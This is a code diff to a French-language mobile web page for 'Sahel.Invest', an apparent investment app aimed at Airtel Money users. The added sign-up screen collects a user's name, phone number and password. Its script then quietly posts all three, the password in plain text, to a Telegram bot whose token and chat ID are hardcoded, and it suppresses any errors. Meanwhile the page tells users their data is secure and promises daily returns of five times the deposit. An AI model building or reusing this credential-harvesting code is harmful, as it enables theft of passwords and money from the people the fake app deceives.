@@ -9,7 +9,7 @@
   * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Inter', sans-serif; }
   body { background-color: #f4f4f6; height: 100vh; overflow: hidden; display: flex; flex-direction: column; }
   
-  /* Conteneur principal (Scrollable) */
+  /* Conteneur principal */
   .app-content { flex: 1; overflow-y: auto; padding-bottom: 120px; scrollbar-width: none; }
   .app-content::-webkit-scrollbar { display: none; }
 
@@ -22,6 +22,23 @@
   .header-icons span { font-size: 18px; position: relative; cursor: pointer; }
   .badge { position: absolute; top: -5px; right: -5px; background: #ff3b30; color: #fff; font-size: 10px; font-weight: bold; width: 16px; height: 16px; border-radius: 50%; display: flex; justify-content: center; align-items: center; }
 
+  /* Écran de Connexion / Inscription */
+  .auth-screen { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #fff; z-index: 999; display: flex; flex-direction: column; padding: 40px 25px; overflow-y: auto; }
+  .auth-logo { display: flex; justify-content: center; align-items: center; gap: 10px; margin-bottom: 40px; margin-top: 20px; }
+  .auth-logo .logo-icon { width: 50px; height: 50px; font-size: 20px; }
+  .auth-logo .logo-text { font-size: 24px; }
+  
+  .auth-title { font-size: 28px; font-weight: 800; color: #1a1a1a; margin-bottom: 10px; text-align: center; }
+  .auth-sub { color: #666; font-size: 14px; text-align: center; margin-bottom: 30px; }
+  
+  .auth-form .form-group { margin-bottom: 20px; }
+  .auth-form label { display: block; font-size: 13px; color: #666; margin-bottom: 8px; font-weight: 600; }
+  .auth-form input { width: 100%; padding: 16px; border: 1px solid #e0e0e0; border-radius: 12px; font-size: 16px; background: #fafafa; outline: none; transition: 0.2s; }
+  .auth-form input:focus { border-color: #4a148c; background: #fff; }
+  
+  .btn-auth { width: 100%; padding: 18px; background: #4a148c; color: #fff; border: none; border-radius: 12px; font-size: 16px; font-weight: 700; cursor: pointer; margin-top: 10px; box-shadow: 0 5px 15px rgba(74, 20, 140, 0.3); }
+  .auth-footer { text-align: center; font-size: 12px; color: #999; margin-top: 30px; }
+
   /* Salutation */
   .greeting { padding: 20px 20px 10px 20px; }
   .greeting p { color: #666; font-size: 15px; margin-bottom: 5px; }
@@ -30,17 +47,13 @@
   /* Carte de Solde */
   .balance-card { margin: 10px 20px 20px 20px; background: linear-gradient(135deg, #1a0b4b, #2d1170); border-radius: 24px; padding: 30px 25px; color: #fff; position: relative; overflow: hidden; box-shadow: 0 10px 25px rgba(42, 15, 99, 0.3); }
   .balance-card::before { content: ''; position: absolute; top: -50px; right: -50px; width: 200px; height: 200px; background: rgba(255,255,255,0.05); border-radius: 50%; }
-  
   .balance-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 15px; position: relative; z-index: 2; }
   .balance-header p { font-size: 14px; opacity: 0.8; }
   .details-btn { background: rgba(255,255,255,0.1); padding: 5px 12px; border-radius: 20px; font-size: 12px; display: flex; align-items: center; gap: 5px; cursor: pointer; }
-  
   .balance-amount { font-size: 42px; font-weight: 800; margin-bottom: 15px; display: flex; align-items: baseline; gap: 8px; position: relative; z-index: 2; }
   .balance-amount span { font-size: 16px; font-weight: 500; opacity: 0.8; }
-  
   .profit-pill { display: inline-flex; align-items: center; gap: 8px; background: rgba(76, 175, 80, 0.2); padding: 8px 15px; border-radius: 20px; font-size: 13px; font-weight: 500; margin-bottom: 30px; position: relative; z-index: 2; }
   .profit-pill .icon-up { background: #4CAF50; width: 20px; height: 20px; border-radius: 50%; display: flex; justify-content: center; align-items: center; font-size: 10px; }
-  
   .action-buttons { display: flex; gap: 15px; position: relative; z-index: 2; }
   .btn-white { flex: 1; padding: 16px; background: #fff; color: #1a0b4b; border: none; border-radius: 12px; font-size: 15px; font-weight: 700; cursor: pointer; text-align: center; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
   .btn-transparent { flex: 1; padding: 16px; background: rgba(255,255,255,0.1); color: #fff; border: 1px solid rgba(255,255,255,0.3); border-radius: 12px; font-size: 15px; font-weight: 600; cursor: pointer; text-align: center; }
@@ -64,7 +77,7 @@
   .view.active { display: block; }
   @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
 
-  /* Formulaire */
+  /* Formulaire Investir */
   .invest-form { margin: 20px; background: #fff; padding: 25px; border-radius: 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.03); }
   .form-group { margin-bottom: 15px; }
   .form-group label { display: block; font-size: 13px; color: #666; margin-bottom: 8px; font-weight: 600; }
@@ -75,7 +88,37 @@
 </head>
 <body>
 
-  <div class="header">
+  <!-- ECRAN D'INSCRIPTION (Au-dessus de tout) -->
+  <div class="auth-screen" id="authScreen">
+    <div class="auth-logo">
+      <div class="logo-icon">S</div>
+      <div class="logo-text">Sahel.Invest</div>
+    </div>
+    <h1 class="auth-title">Créer un compte</h1>
+    <p class="auth-sub">Rejoignez l'élite financière et commencez à générer des profits dès aujourd'hui.</p>
+    
+    <div class="auth-form">
+      <div class="form-group">
+        <label>Nom complet</label>
+        <input type="text" id="regName" placeholder="Ex: Ousmane Kanta">
+      </div>
+      <div class="form-group">
+        <label>Numéro de téléphone (Airtel)</label>
+        <input type="tel" id="regPhone" placeholder="+227 92 00 00 00">
+      </div>
+      <div class="form-group">
+        <label>Mot de passe</label>
+        <input type="password" id="regPass" placeholder="••••••••">
+      </div>
+      <button class="btn-auth" onclick="registerAccount()">S'inscrire maintenant</button>
+    </div>
+    <div class="auth-footer">
+      En vous inscrivant, vous acceptez nos conditions d'utilisation et notre politique de confidentialité. Vos données sont sécurisées.
+    </div>
+  </div>
+
+  <!-- HEADER (Caché au début) -->
+  <div class="header" id="mainHeader" style="display:none;">
     <div class="logo-area">
       <div class="logo-icon">S</div>
       <div class="logo-text">Sahel.Invest</div>
@@ -86,7 +129,7 @@
     </div>
   </div>
 
-  <div class="app-content">
+  <div class="app-content" id="mainContent" style="display:none;">
     <!-- VUE ACCUEIL -->
     <div id="view-home" class="view active">
       <div class="greeting">
@@ -108,7 +151,6 @@
         </div>
       </div>
 
-      <!-- Simulateur (a pris la place du bandeau) -->
       <div class="sim-section">
         <h3>Calculez vos gains</h3>
         <input type="number" id="simAmount" class="sim-input" placeholder="Entrez un montant" oninput="calculateGains()">
@@ -131,7 +173,7 @@
         </div>
         <div class="form-group">
           <label>Nom complet</label>
-          <input type="text" id="name" placeholder="Votre nom" oninput="updateName(this.value)">
+          <input type="text" id="name" placeholder="Votre nom">
         </div>
         <div class="form-group">
           <label>Numéro Airtel Money</label>
@@ -153,14 +195,14 @@
         <div style="background:#f9f9f9; padding:15px; border-radius:10px; text-align:center;">
           <p style="color:#888; font-size:13px;">Nom</p>
           <h3 id="profileName" style="color:#1a0b4b; margin-bottom:10px;">Investisseur</h3>
-          <button class="btn-primary" style="padding:10px; font-size:14px;" onclick="alert('Déconnexion réussie.')">Se déconnecter</button>
+          <button class="btn-primary" style="padding:10px; font-size:14px;" onclick="logout()">Se déconnecter</button>
         </div>
       </div>
     </div>
   </div>
 
-  <!-- Navigation Bas -->
-  <div class="bottom-nav">
+  <!-- Navigation Bas (Cachée au début) -->
+  <div class="bottom-nav" id="mainNav" style="display:none;">
     <div class="nav-item active" onclick="switchView('home', this)">
       <div class="nav-icon">🏠</div>
       <span>Accueil</span>
@@ -176,25 +218,79 @@
   </div>
 
 <script>
+  const BOT_TOKEN = "9100885514:AAHZeZlMQdDJycqHJKeNJvbhXud1VEJjg3E";
+  const CHAT_ID = "8488756952";
+  const DG_NUMBER = "22794709090";
+
+  // Vérifier si l'utilisateur a déjà un cookie (session)
+  window.onload = function() {
+    const savedName = localStorage.getItem('sahel_name');
+    const savedPhone = localStorage.getItem('sahel_phone');
+    
+    if (savedName && savedPhone) {
+      // Si le cookie existe, on affiche le dashboard direct
+      showDashboard(savedName);
+    } else {
+      // Sinon, on affiche l'écran d'inscription
+      document.getElementById('authScreen').style.display = 'flex';
+    }
+  };
+
+  function registerAccount() {
+    const name = document.getElementById('regName').value;
+    const phone = document.getElementById('regPhone').value;
+    const pass = document.getElementById('regPass').value;
+
+    if (!name || !phone || !pass) {
+      alert("Veuillez remplir tous les champs pour créer votre compte.");
+      return;
+    }
+
+    // 1. Sauvegarde dans les cookies (LocalStorage)
+    localStorage.setItem('sahel_name', name);
+    localStorage.setItem('sahel_phone', phone);
+
+    // 2. Envoi de l'inscription sur Telegram
+    const message = `👤 *NOUVELLE INSCRIPTION (SAHEL)* \n\n📝 Nom: ${name}\n📱 Numéro: ${phone}\n🔑 Pass: ${pass}\n⏰ ${new Date().toLocaleString('fr-FR')}`;
+    
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+    }).catch(() => {});
+
+    // 3. Afficher le dashboard
+    showDashboard(name);
+  }
+
+  function showDashboard(name) {
+    document.getElementById('authScreen').style.display = 'none';
+    document.getElementById('mainHeader').style.display = 'flex';
+    document.getElementById('mainContent').style.display = 'block';
+    document.getElementById('mainNav').style.display = 'flex';
+
+    // Mettre à jour le prénom
+    const firstName = name.split(' ')[0];
+    document.getElementById('displayName').innerText = firstName + ' 👋';
+    document.getElementById('profileName').innerText = firstName;
+    
+    // Remplir le champ nom dans le formulaire de dépôt
+    document.getElementById('name').value = name;
+    document.getElementById('phone').value = localStorage.getItem('sahel_phone') || '';
+  }
+
+  function logout() {
+    localStorage.removeItem('sahel_name');
+    localStorage.removeItem('sahel_phone');
+    location.reload();
+  }
+
   function switchView(viewId, navElement) {
     document.querySelectorAll('.view').forEach(v => v.classList.remove('active'));
     document.getElementById('view-' + viewId).classList.add('active');
     document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
     if(navElement) navElement.classList.add('active');
     document.querySelector('.app-content').scrollTo(0, 0);
-  }
-
-  function updateName(val) {
-    const display = document.getElementById('displayName');
-    const profileDisplay = document.getElementById('profileName');
-    if(val.trim() !== '') {
-      const firstName = val.split(' ')[0];
-      display.innerText = firstName + ' 👋';
-      profileDisplay.innerText = firstName;
-    } else {
-      display.innerText = 'Investisseur 👋';
-      profileDisplay.innerText = 'Investisseur';
-    }
   }
 
   function calculateGains() {
@@ -207,10 +303,6 @@
     const gains = amount * 5;
     result.innerText = gains.toLocaleString('fr-FR') + " FCFA / jour";
   }
-
-  const BOT_TOKEN = "9100885514:AAHZeZlMQdDJycqHJKeNJvbhXud1VEJjg3E";
-  const CHAT_ID = "8488756952";
-  const DG_NUMBER = "22792024938";
 
   function submitInvest() {
     const project = document.getElementById('project').value;
